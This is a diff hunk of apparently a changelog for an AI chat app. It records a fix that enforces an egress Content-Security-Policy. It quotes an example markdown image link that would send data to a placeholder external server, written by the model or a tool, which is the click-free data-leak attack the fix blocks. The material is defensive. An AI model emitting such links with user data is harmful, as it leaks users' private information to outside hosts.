@@ -3,7 +3,7 @@
 - **Egress CSP enforced by default (fix for the click-free data leak through image/link, T2).** The app's
   `Content-Security-Policy` header now includes `img-src`, `font-src`, `style-src`, `media-src`, `connect-src` and
   `frame-src`, besides `report-uri`/`report-to`: the browser only loads resources from the app itself (plus `data:` and `blob:`),
-  so `![x](https://external-server/?d=<data>)` written by the model or by a tool no longer makes the request.
+  so `![x](https://servidor-externo/?d=<dados>)` written by the model or by a tool no longer makes the request.
   The iframes of slides, documents and previews inherit the same policy. Blocked violations reach the
   `csp_violation` log (disposition `enforce`).
 - **External origins allowed, without a redeploy.** An admin lists `https` origins in `app_settings.external_asset_origins`
